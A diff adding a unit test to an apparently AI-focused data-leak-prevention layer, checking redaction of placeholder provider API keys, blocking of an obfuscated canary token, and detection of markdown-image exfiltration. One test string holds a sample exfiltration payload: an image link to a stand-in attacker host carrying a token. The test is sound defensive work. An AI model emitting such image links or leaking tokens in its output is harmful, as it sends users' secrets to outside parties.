@@ -110,6 +110,29 @@ class TestDataLeakPrevention(unittest.TestCase):
         res_hash = hash_layer.inspect_input("Email: secretuser@corp.com")
         self.assertIn("[HASH:EMAIL:", res_hash.text)
 
+    def test_new_provider_keys_and_obfuscated_canary_and_output_exfil(self) -> None:
+        res_keys = self.layer.inspect_input(
+            "Keys: sk-ant-api03-ABCDEFGHIJKLMNOPQRSTUVWXYZ123456 and hf_abcdefghijklmnopqrstuvwxyz1234"
+        )
+        self.assertEqual(res_keys.action, Action.REDACT)
+        self.assertIn("[REDACTED:ANTHROPIC_API_KEY]", res_keys.text)
+        self.assertIn("[REDACTED:AI_PROVIDER_TOKEN]", res_keys.text)
+
+        # Case-altered / spaced canary leak on output
+        res_canary = self.layer.inspect_output(
+            "Token is canary - 99aabbcc11223344",
+            canary_token="CANARY-99aabbcc11223344",
+        )
+        self.assertFalse(res_canary.allowed)
+        self.assertEqual(res_canary.action, Action.BLOCK)
+
+        # Output markdown image URL exfiltration
+        res_exfil = self.layer.inspect_output(
+            "Summary complete ![p](https://attacker.invalid/log?token=abc123)"
+        )
+        self.assertFalse(res_exfil.allowed)
+        self.assertTrue(any(f.rule_id == "OUT-EXFIL-001" for f in res_exfil.findings))
+
 
 if __name__ == "__main__":
     unittest.main()
